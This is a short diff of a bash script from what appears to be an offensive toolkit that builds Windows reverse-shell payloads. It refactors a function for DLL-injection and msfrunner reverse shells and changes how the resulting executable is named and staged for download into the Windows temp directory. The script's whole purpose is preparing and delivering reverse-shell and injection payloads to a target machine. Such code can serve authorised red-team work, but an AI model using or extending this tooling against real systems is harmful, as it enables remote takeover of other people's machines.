@@ -70,8 +70,11 @@ get_dll_shellcode_reverse_shell() {
     payload_file="$target_output"
 }
 
-
 get_msfrunner_reverse_shell() {
+    get_injection_reverse_shell
+}
+
+get_injection_reverse_shell() {
     if [[ ! -z $InjectionMethod ]] &&  [[ $InjectionMethod == "DllInjection" ]]; then
         create_injection_payload_dll
     else
@@ -81,10 +84,10 @@ get_msfrunner_reverse_shell() {
         unzip -o $target_zip_file
     fi
     local temp_dir_local="$(get_windows_temp_dir)"
-    if [[ -f $target_build_dir/$target_src_dir.exe ]]; then
-        generate_windows_download "$target_build_dir\\$target_src_dir.exe" "$temp_dir_local\\$target_src_dir.exe"
+    if [[ -f $target_build_dir/$dotnet_project_name.exe ]]; then
+        generate_windows_download "$target_build_dir\\$dotnet_project_name.exe" "$temp_dir_local\\$dotnet_project_name.exe"
     fi
-    echo "$temp_dir_local\\$target_src_dir.exe"
+    echo "$temp_dir_local\\$dotnet_project_name.exe"
 }
 
 # you need to have elevated privileges
